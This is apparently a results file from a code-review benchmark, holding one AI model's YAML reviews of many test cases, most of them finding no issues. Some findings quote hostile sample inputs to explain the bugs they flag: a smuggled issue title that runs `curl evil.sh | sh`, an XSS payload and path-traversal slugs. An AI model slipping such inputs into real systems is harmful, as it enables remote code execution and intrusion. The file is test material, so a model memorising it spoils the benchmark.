@@ -1,0 +1,409 @@
+{
+ "label": "claude-code__sonnet-5.5-medium",
+ "model": "claude-code__sonnet-5.5-medium",
+ "extra": {
+  "harness": "Claude Code session"
+ },
+ "cases": {
+  "fp-clean-address-split-cleanup": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-vue-profile-bio": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/components/ProfileAbout.vue\n      issue_header: |\n        XSS via unsanitized bio\n      issue_content: |\n        `renderMarkdown` output is rendered with `v-html` without going through `sanitizeHtml`. `marked` passes raw HTML through, so a user whose bio contains `<img src=x onerror=...>` or `<script>`/`<a href=\"javascript:...\">` gets script execution in every visitor's browser when the profile is viewed. `ProfileStatus.vue` sanitizes correctly, but the bio path does not.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        const bioHtml = computed(() => renderMarkdown(props.bio))\n      improved_code: |\n        const bioHtml = computed(() => sanitizeHtml(renderMarkdown(props.bio)))\n  security_concerns: |\n    Cross-site scripting (XSS): the profile bio is converted from user-controlled Markdown to HTML and injected with `v-html` in `ProfileAbout.vue` without `sanitizeHtml`. Raw HTML in the bio (for example `<img src=x onerror=...>`) executes in any visitor's session. Also import and apply `sanitizeHtml` there.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-deep-links": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-due-dates": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-api-keys": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-pr-labels-workflow": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-gha-matrix-tests": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-npm-release-workflow": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-sh-release-prune": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        scripts/deploy/prune-releases.sh\n      issue_header: |\n        Unvalidated keep\n      issue_content: |\n        `keep` is used in arithmetic without validation, although `deploy.sh` validates the other numeric settings with `require_uint`. With `KEEP_RELEASES=0`, `tail -n +1` selects every release for removal, including the live one that `current` points to, right after a healthy deploy. The running service then loses its files, and the next restart or rollback has nothing to load. A non-numeric value such as `KEEP_RELEASES=abc` makes the script abort after the deploy, so `deploy.sh` exits non-zero for a deploy that succeeded. Require `keep` to be a number of at least 1, and never remove the release that `current` points to.\n      start_line: 17\n      end_line: 17\n      existing_code: |\n        keep=\"$1\"\n      improved_code: |\n        keep=\"$1\"\n        require_uint \"$keep\"\n        [ \"$keep\" -ge 1 ] || die \"keep must be at least 1\"\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-billing-period": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/billing/charge.ts\n      issue_header: |\n        Ineffective Retry\n      issue_content: |\n        Per `docs/billing.md`, the PSP stores the response to the first request for a given idempotency key for 24 hours and replays it for later requests with that key. If the first attempt gets a 5xx answer, the retries reuse the same key, so the PSP can replay the stored 5xx. All three attempts then fail with the same error, and the backoff only adds delay. Timeouts are different, since no response was stored yet. A 5xx retry only works if the PSP does not store 5xx responses. Either confirm that behavior or stop retrying 5xx with the same key.\n      start_line: 24\n      end_line: 24\n      existing_code: |\n        return error instanceof PspError && error.timedOut\n      improved_code: |\n        return error instanceof PspError && error.timedOut\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-notification-retry": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        tasks/schedule.py\n      issue_header: |\n        Uncaught Zone Error\n      issue_content: |\n        `recipient_zone` is meant to fall back to UTC for any bad zone name, but it only catches `ZoneInfoNotFoundError` and `ValueError`. `ZoneInfo` can also raise `OSError` subclasses for names that resolve to a directory or an unreadable file, for example `\"America\"` or `\"Europe\"`, as `IsADirectoryError` or `PermissionError`. A recipient whose stored timezone is such a value makes `next_send_time` raise inside `send_notification`. The exception is not retryable, so the notification is never sent, despite the docstring promising it will not \"fail the send\".\n      start_line: 19\n      end_line: 19\n      existing_code: |\n        except (ZoneInfoNotFoundError, ValueError):\n      improved_code: |\n        except (ZoneInfoNotFoundError, ValueError, OSError):\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-gha-docker-publish": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        .github/workflows/docker-publish.yml\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        The workflow rejects any tag whose commit is not an ancestor of `origin/main`. The docs and `image-tags.sh` both promise releases for older lines (`v1.3.9`, a fix for an older line, publishing `1.3.9` and `1.3`). Such a fix normally lives on a maintenance branch and is not reachable from `main`. In that case the job fails at this step and the image is never published, so the older-line path in the tag logic cannot be reached. Either allow release branches here (for example a list of allowed branches) or change the docs to say older-line fixes must be on `main`.\n      start_line: 30\n      end_line: 31\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-report-export-worker": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-ts-session-cleanup-job": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-py-signed-cursor": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-push-token": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-sql-backfill-loop": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        scripts/backfill_email_normalized.py\n      issue_header: |\n        Infinite Loop\n      issue_content: |\n        The batch subquery selects `ORDER BY id LIMIT n` among all rows with a non-NULL `email`. It does not exclude rows that are already backfilled. Every batch therefore re-updates the same first `n` rows. Once the table has at least `batch_size` customers with an email, each batch returns exactly `batch_size`, so the `updated < batch_size` stop condition is never met. The script loops forever, never reaches later rows, and keeps generating write load and dead tuples. It is also not resumable as the runbook claims. Add a `email_normalized IS NULL` filter so each batch picks only unprocessed rows and the loop ends with a short batch.\n      start_line: 20\n      end_line: 20\n      existing_code: |\n        WHERE email IS NOT NULL\n      improved_code: |\n        WHERE email IS NOT NULL\n          AND email_normalized IS NULL\n    - relevant_file: |\n        tests/test_backfill_email_normalized.py\n      issue_header: |\n        Tests Miss Bug\n      issue_content: |\n        `FakeConn` returns scripted row counts and never evaluates the SQL. The tests therefore pass even though `BATCH_SQL` re-selects already-updated rows and the real run never terminates. Nothing checks that the query only targets rows with `email_normalized IS NULL`. Consider an integration test against a real Postgres, or at least an assertion on the SQL text.\n      start_line: 28\n      end_line: 31\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-sh-env-render": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        scripts/render-env.sh\n      issue_header: |\n        Secrets world-readable\n      issue_content: |\n        The secrets are appended to `$target.new` with the default umask, and `chmod 600` runs only after all of them are written. On a host with umask 022 the file is readable by other local users for the whole fetch loop (one SSM call per key). The test only checks the mode after the final `mv`, so it does not catch this.\n      start_line: 47\n      end_line: 47\n      existing_code: |\n        rm -f \"$target.new\"\n      improved_code: |\n        rm -f \"$target.new\"\n        (umask 077; : >\"$target.new\")\n    - relevant_file: |\n        scripts/render-env.sh\n      issue_header: |\n        Leftover secrets file\n      issue_content: |\n        If any `fetch` fails partway (missing parameter, multi-line value, throttling), the script exits and leaves the partial `$target.new` on disk. It holds already-decrypted secrets and may not be mode 600. The `EXIT` trap removes only `$work`. The failure test checks that the old `.env` is intact but not that `.env.new` is gone.\n      start_line: 25\n      end_line: 25\n      existing_code: |\n        trap 'rm -rf \"$work\"' EXIT\n      improved_code: |\n        trap 'rm -rf \"$work\" \"$target.new\"' EXIT\n  security_concerns: |\n    Sensitive information exposure: `render-env.sh` writes decrypted SSM secrets to `$target.new` before restricting permissions to 600. Under a permissive umask they are briefly readable by other local users. A failed run can also leave the partial file behind.\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-report-recipients": {
+   "content": "review:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        reports/tasks.py\n      issue_header: |\n        Mutable Default Argument\n      issue_content: |\n        `collect_recipients` has a default of `recipients: list[str] = []` and appends to that list in place. The default list is created once and shared by every call that omits the argument. `send_monthly_reports` calls `collect_recipients(session, tenant.id)` without it, so subscribers accumulate across tenants in the same run, and across runs in the same long-lived worker process. The second tenant's report is then mailed to the first tenant's subscribers as well. This sends one tenant's invoice totals to another tenant's addresses. It also grows the list indefinitely and sends duplicate or stale recipients on later months. The tests don't catch it. The `collect_recipients` test always passes an explicit list, and the task tests use a single tenant or patch out `collect_recipients`.\n      start_line: 31\n      end_line: 36\n      existing_code: |\n        def collect_recipients(session: Session, tenant_id: int, recipients: list[str] = []) -> list[str]:\n            \"\"\"The tenant's active subscribers, after any addresses the caller passes in, without duplicates.\"\"\"\n            for email in subscriber_emails(session, tenant_id):\n                if email.lower() not in {known.lower() for known in recipients}:\n                    recipients.append(email)\n            return recipients\n      improved_code: |\n        def collect_recipients(session: Session, tenant_id: int, recipients: list[str] | None = None) -> list[str]:\n            \"\"\"The tenant's active subscribers, after any addresses the caller passes in, without duplicates.\"\"\"\n            result = list(recipients or [])\n            known = {address.lower() for address in result}\n            for email in subscriber_emails(session, tenant_id):\n                if email.lower() not in known:\n                    known.add(email.lower())\n                    result.append(email)\n            return result\n  security_concerns: |\n    Sensitive information exposure: because of the shared mutable default in `collect_recipients`, a tenant's monthly report (invoice counts and totals) can be e-mailed to subscribers of other tenants. The second and later tenants processed in a single task run, or in later runs in the same worker, receive the previous tenants' subscribers as recipients.\n",
+   "finish": "stop"
+  },
+  "fp-clean-asyncio-sitemap-crawler": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-ts-i18n-plural": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-avatar-upload": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        app/avatars/routes.py\n      issue_header: |\n        Path Traversal\n      issue_content: |\n        The client-supplied `file.filename` is used as-is to build `target = directory / name`. Only the suffix is validated, so a multipart filename like `../../x.png` or an absolute path like `/srv/app/static/x.png` passes the suffix and signature checks. `directory / \"/abs/path\"` discards `directory`, and `..` segments escape it. The upload then writes (and `os.replace`s over) a file outside the user's avatar folder, which any signed-in user can trigger for their own `user_id`. Because `keep_only(directory, target.name)` still runs on the user's folder, the user's existing avatars are also deleted. Reduce the name to its final component, or run it through `safe_child`, before use.\n      start_line: 53\n      end_line: 53\n      existing_code: |\n        target = directory / name\n      improved_code: |\n        target = directory / Path(name).name\n  security_concerns: |\n    Path traversal / arbitrary file write: the upload handler joins the unsanitized multipart `filename` onto the user's avatar directory (`directory / name`). A filename such as `../../other/x.png` or an absolute path with an allowed image suffix and a valid image header makes the service write outside `AVATAR_ROOT`. It can also overwrite files that the service account can write. Only the suffix and magic bytes are checked, so a signed-in user can use this against their own `user_id`.\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-password-reset": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/auth/reset.ts\n      issue_header: |\n        Insecure Token\n      issue_content: |\n        The password reset token comes from `Math.random()`, which is not a cryptographically secure generator. Its output is predictable, and `toString(36).slice(2)` gives only about 40-50 bits per call. An attacker who can observe a few outputs from the same V8 process (for example by requesting resets for their own account) can recover the PRNG state and predict tokens issued to other users. They can then take over those accounts through `/password/reset-confirm`. That endpoint has no rate limiting, so guessing is cheap. Use `crypto.randomBytes`, which the file already imports.\n      start_line: 14\n      end_line: 14\n      existing_code: |\n        return Math.random().toString(36).slice(2) + Math.random().toString(36).slice(2)\n      improved_code: |\n        return crypto.randomBytes(32).toString('base64url')\n  security_concerns: |\n    Weak token generation: reset tokens in `src/auth/reset.ts` are built from `Math.random()`, which is predictable. This allows account takeover through the password reset flow. Generate them with `crypto.randomBytes(32)` instead.\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-notes-archive": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/notes/repository.ts\n      issue_header: |\n        Cross-tenant data modification\n      issue_content: |\n        `archiveNotes` receives `tenantId` but the `UPDATE` never filters on it. It only matches `id = ANY($1)`. Any authenticated tenant can POST `/notes/archive` with note ids belonging to another tenant and archive them. This is an IDOR. The note ids are UUIDs, so they are hard to guess, but they are not secret, and every other query in this file scopes by `tenant_id`. The `tenantId` is only used in the log line, and the returned ids include the other tenant's notes.\n      start_line: 102\n      end_line: 108\n      existing_code: |\n        const rows = await db.query<{ id: string }>(\n            `UPDATE notes\n                SET archived_at = now()\n              WHERE id = ANY($1::uuid[]) AND archived_at IS NULL\n              RETURNING id`,\n            [ids],\n          )\n      improved_code: |\n        const rows = await db.query<{ id: string }>(\n            `UPDATE notes\n                SET archived_at = now()\n              WHERE tenant_id = $1 AND id = ANY($2::uuid[]) AND archived_at IS NULL\n              RETURNING id`,\n            [tenantId, ids],\n          )\n  security_concerns: |\n    Broken access control: `archiveNotes` updates notes by id without a `tenant_id` condition, so a tenant can archive another tenant's notes by submitting their ids to `POST /notes/archive`.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-celery-email-batch": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 4\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        mailing/tasks.py\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        A permanent `SMTPSenderRefused` (for example a 5xx for a rejected `FROM_ADDRESS` or a policy block) is handled by releasing the row and re-raising. The outer handler then retries the whole chunk with backoff (up to 5 times). Every retry hits the same refusal on the first subscriber. After `max_retries` the chunk fails and every subscriber in it is silently dropped: nothing is marked `failed` or `refused`, and no follow-up is queued. The transient (4xx) and permanent (5xx) sender cases are not told apart, unlike the recipient and data cases. Permanent sender refusals should be handled differently from transient ones.\n      start_line: 94\n      end_line: 96\n    - relevant_file: |\n        mailing/tasks.py\n      issue_header: |\n        Poisoned Chunk\n      issue_content: |\n        The claim is committed before `build_message` and `send_message` run. Any exception that is not an `SMTPException` or `OSError` (for example a `ValueError` or `UnicodeError` from building the message, or a DB error from `mark`) escapes the inner handlers and the outer handler. The task fails without a retry and the row stays in `sending` forever. The rest of the chunk is never attempted because there is no per-subscriber isolation. One bad subscriber record (say, an address that the header policy rejects) can therefore stop up to 199 other deliveries. Those subscribers keep no `campaign_deliveries` row, so they are not retried until `send_campaign` is run again.\n      start_line: 81\n      end_line: 82\n    - relevant_file: |\n        mailing/tasks.py\n      issue_header: |\n        Lost Deferrals\n      issue_content: |\n        Deferred subscribers have their claim rows deleted by `release`, and the follow-up is only queued after the loop with a bare `apply_async`. If that call raises (broker unavailable), or the worker dies after the loop and before the call, the task fails with no retry. The deferred subscribers then have neither a delivery row nor a pending follow-up, so they are never retried or recorded as `failed`. The deferred ids are also held only in memory until then.\n      start_line: 102\n      end_line: 103\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-pdf-invoice-render": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-py-geo-nearby": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sql-tenant-rls": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-celery-invoice-import": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-coupon-redeem": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-ts-tenant-slug": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/workspaces/slug.ts\n      issue_header: |\n        Path Traversal\n      issue_content: |\n        `SLUG_PATTERN` has no `^`/`$` anchors, so `test()` passes whenever the slug contains at least one valid character anywhere. A slug such as `../../etc/cron.d` (or `x/../../tmp/y`) is 3-40 characters long, does not start or end with a dash, is not reserved, and contains `[a-z0-9-]`, so `slugProblem` returns null and `POST /workspaces` stores it. `workspaceDir` then does `path.join(STORAGE_ROOT, slug)`, which resolves outside the storage root. The `startsWith(dir + path.sep)` check in `assetPath` only compares against that already-escaped directory, so it does not stop this. Any authenticated user can create such a workspace and then use `PUT /:slug/assets/:name` to write files with the allowed extensions (`.png`, `.svg`, `.css` and so on) into arbitrary directories the process can write to, or read such files back with GET. The unit tests do not cover malformed slugs, so this goes unnoticed.\n      start_line: 1\n      end_line: 1\n      existing_code: |\n        const SLUG_PATTERN = /[a-z0-9-]+/\n      improved_code: |\n        const SLUG_PATTERN = /^[a-z0-9-]+$/\n  security_concerns: |\n    Path traversal: the unanchored `SLUG_PATTERN` in `src/workspaces/slug.ts` lets a user register a workspace whose slug contains `/` and `..`. Asset reads and writes then escape `STORAGE_ROOT`. For example, with slug `../../srv/www`, an uploaded `x.css` lands at `/srv/www/x.css`. Anchoring the regex, and optionally re-checking in `workspaceDir` that the resolved directory is inside `STORAGE_ROOT`, fixes it.\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-vue-task-board": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/components/TaskColumn.vue\n      issue_header: |\n        Lost Reactivity\n      issue_content: |\n        `status` and `query` are destructured from the `props` variable. This copies the values once at setup, and Vue's reactive props destructure only applies when destructuring directly from `defineProps()`. The `computed` therefore keeps using the initial `query` (an empty string) forever. Typing in the filter input will not filter the cards. Read `props.query` and `props.status` inside the computed and the drop handler instead.\n      start_line: 16\n      end_line: 18\n      existing_code: |\n        const { status, query } = props\n\n        const visible = computed(() => props.tasks.filter((task) => task.status === status && matchesQuery(task, query)))\n      improved_code: |\n        const visible = computed(() =>\n          props.tasks.filter((task) => task.status === props.status && matchesQuery(task, props.query)),\n        )\n    - relevant_file: |\n        src/components/TaskColumn.vue\n      issue_header: |\n        Lost Reactivity\n      issue_content: |\n        The drop handler emits the destructured `status`, a non-reactive copy made at setup. It is only correct while the prop never changes. Use `props.status` so the emitted value follows the prop.\n      start_line: 27\n      end_line: 27\n      existing_code: |\n        emit('drop-task', id, status)\n      improved_code: |\n        emit('drop-task', id, props.status)\n    - relevant_file: |\n        src/stores/tasks.ts\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        After a successful `moveTask`, the server response is discarded and the store keeps only the optimistic copy. Server-side changes such as a new `position` are never applied, and nothing reloads. `ordered` sorts by `position`, so a moved task can show in the wrong order until the next `load()`. Apply the `api.put` result with `replaceTask`, or reload after success.\n      start_line: 44\n      end_line: 44\n      existing_code: |\n        await api.put<Task>(`/tasks/${id}/status`, { status })\n      improved_code: |\n        const saved = await api.put<Task>(`/tasks/${id}/status`, { status })\n        replaceTask(this.tasks, saved)\n    - relevant_file: |\n        src/stores/tasks.ts\n      issue_header: |\n        Unneeded Request\n      issue_content: |\n        `moveTask` does not check whether `previous.status` already equals `status`. Dropping a card back onto its own column, which is easy to do in drag and drop, sends a PUT request and flips the moving state for no change. Return early when the status is unchanged.\n      start_line: 41\n      end_line: 41\n      existing_code: |\n        moving.add(id)\n      improved_code: |\n        if (previous.status === status) {\n          return\n        }\n        moving.add(id)\n    - relevant_file: |\n        src/stores/tasks.ts\n      issue_header: |\n        Silent Failure\n      issue_content: |\n        `load()` now swallows errors, but `setStatus` still does `await this.load()` after its PUT. When the reload fails, `setStatus` resolves normally and the caller sees success while the list stays stale. Only `loadError` signals the failure. Callers that rely on `setStatus` throwing will not notice.\n      start_line: 26\n      end_line: 31\n",
+   "finish": "stop"
+  },
+  "fp-clean-sql-soft-delete-unique": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sql-partition-maintenance": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-order-pagination": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/orders/repository.ts\n      issue_header: |\n        Off-by-one pagination\n      issue_content: |\n        `page` is 1-based (default 1, documented as \"the first page is 1\", minimum enforced as 1), but the offset is computed as `page * limit`. Page 1 therefore skips the first `limit` orders, and every request returns the wrong slice. With the default `page=1&pageSize=20`, the newest 20 orders are never returned. The tests do not catch this because they only check the first four params and never the offset.\n      start_line: 61\n      end_line: 61\n      existing_code: |\n        const offset = query.page * limit\n      improved_code: |\n        const offset = (query.page - 1) * limit\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-feature-flags": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-gha-pr-preview": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sh-log-rotate": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-rn-auth-refresh": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/api/client.ts\n      issue_header: |\n        Stale Token On Retry\n      issue_content: |\n        On a 401, `refreshTokens()` obtains a new access token, but the retry reuses the `request` object built earlier. Its `headers` still hold the old `Authorization: Bearer <old token>`. The retry is therefore sent with the rejected token and very likely returns 401 again. The code then calls `clearTokens()` and throws `UnauthorizedError`, so a user with a valid refresh token is signed out. This happens whenever the server rejects an access token that still looks fresh, for example after server-side revocation or clock skew. The retry-after-401 path never works as intended. The test does not catch it because it never checks the header on the retried call.\n      start_line: 20\n      end_line: 21\n      existing_code: |\n        await refreshTokens()\n        const retried = await fetch(url, request)\n      improved_code: |\n        const newToken = await refreshTokens()\n        const retryHeaders = new Headers(headers)\n        retryHeaders.set('Authorization', `Bearer ${newToken}`)\n        const retried = await fetch(url, { ...init, headers: retryHeaders })\n    - relevant_file: |\n        src/api/client.test.ts\n      issue_header: |\n        Test Misses Header\n      issue_content: |\n        The \"refreshes and retries once when the server answers 401\" test only checks the call count and the status. It does not check that the retried request carries the newly issued access token. This is why the stale-`Authorization`-header bug in `apiFetch` passes unnoticed. Assert on `fetchMock.mock.calls[2][1].headers`.\n      start_line: 101\n      end_line: 102\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-release-symlink-deploy": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-infinite-list": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-pg-backup-rotation": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-gha-issue-triage": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        .github/workflows/issue-triage.yml\n      issue_header: |\n        Script Injection\n      issue_content: |\n        `${{ github.event.issue.title }}` is expanded into the shell script text before the shell runs. Any user who can open an issue controls the title. A title such as `x\"; curl evil.sh | sh; \"` or one containing `$(...)` or backticks runs arbitrary commands on the runner. Those commands run with the job's `GH_TOKEN`, which has `issues: write`. Even an ordinary title with a double quote or backtick breaks the step. The body is already passed safely through an env var, so the title should be too.\n      start_line: 36\n      end_line: 37\n      existing_code: |\n        title=\"${{ github.event.issue.title }}\"\n        labels=$(bash scripts/triage/labels-for.sh .github/triage-keywords.txt \"$title\" \"$ISSUE_BODY\" \"$RUNNER_TEMP/labels.txt\")\n      improved_code: |\n        labels=$(bash scripts/triage/labels-for.sh .github/triage-keywords.txt \"$ISSUE_TITLE\" \"$ISSUE_BODY\" \"$RUNNER_TEMP/labels.txt\")\n  security_concerns: |\n    Script injection: the workflow interpolates the attacker-controlled `github.event.issue.title` directly into a `run:` script. Anyone who can open an issue can execute arbitrary shell commands in the runner. Those commands run with the job's `GITHUB_TOKEN`, which has `issues: write`, so they can edit issues. Fix this by passing the title through an `env:` variable (for example `ISSUE_TITLE: ${{ github.event.issue.title }}`) and referencing `\"$ISSUE_TITLE\"` in the script.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-unread-badge": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-ts-ws-presence": {
